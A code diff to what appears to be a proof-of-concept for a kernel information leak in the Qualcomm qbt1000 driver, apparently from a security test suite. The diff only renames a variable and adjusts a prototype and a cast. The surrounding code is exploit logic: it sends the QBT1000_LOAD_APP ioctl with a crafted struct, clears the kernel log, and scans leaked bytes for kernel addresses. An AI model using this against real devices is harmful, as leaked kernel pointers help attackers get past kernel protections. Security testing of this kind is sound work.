@@ -197,6 +197,7 @@ static void setup_ipc_server(void) {
 
 static void *do_ipc_stuff(void *ignore) { setup_ipc_server(); return ignore; }
 
+int main2(void);
 int main2() {
   int i;
   int fd = open("/dev/qbt1000", O_RDWR);
@@ -204,24 +205,24 @@ int main2() {
     return 1;
   }
 
-  struct qbt1000_app app;
+  struct qbt1000_app ap;
 
   unsigned char *line = malloc(4096);
   memset(line, 0, 4096);
 
   system("dmesg -c");
 
-  memset(&app, 0x41, sizeof(app));
+  memset(&ap, 0x41, sizeof(ap));
 
-  app.app_handle = malloc(64);
-  if (!app.app_handle) {
+  ap.app_handle = malloc(64);
+  if (!ap.app_handle) {
     close(fd);
     return 1;
   }
 
-  ioctl(fd, QBT1000_LOAD_APP, &app);
+  ioctl(fd, QBT1000_LOAD_APP, &ap);
 
-  free(app.app_handle);
+  free(ap.app_handle);
   unsigned offset;
   unsigned bytes_leaked;
   unsigned char leaked_bytes[256];
@@ -265,7 +266,7 @@ int main2() {
 
 #define KERN_ADDR 0xffffffc000000000
   // let's do some post-processing to see if we got some pointers
-  for (i = 0; (unsigned int)i < bytes_leaked - (unsigned int)(sizeof(size_t) - 1); i++) {
+  for (i = 0; (unsigned int)i < bytes_leaked - (sizeof(size_t) - 1); i++) {
     size_t *c = (size_t *)(&leaked_bytes[i]);
     if ((*c & KERN_ADDR) == KERN_ADDR) {
       printf("KERNEL ADDRESS LEAKED = 0x%016lx\n", (unsigned long)*c);
